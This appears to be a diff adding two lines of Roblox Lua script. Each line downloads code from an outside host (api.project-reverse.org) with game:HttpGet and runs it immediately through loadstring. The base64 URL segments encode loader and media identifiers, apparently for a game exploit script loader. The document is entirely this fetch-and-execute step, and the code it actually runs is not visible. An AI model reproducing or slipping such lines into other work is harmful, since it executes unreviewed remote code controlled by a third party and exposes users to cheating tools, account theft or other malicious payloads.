@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjRhOGE5ZWViLTAyMjMtNDdlNi04YmQyLTJjNTM0NWJkMDhmMiIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJzYWJkaXZpbmVzcGluIn19"))()
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjRhOGE5ZWViLTAyMjMtNDdlNi04YmQyLTJjNTM0NWJkMDhmMiIsImtpbmQiOiJtZWRpYSIsInZpc3VhbCI6eyJpZCI6InNhYmRpdmluZXNwaW4ifX0"))()
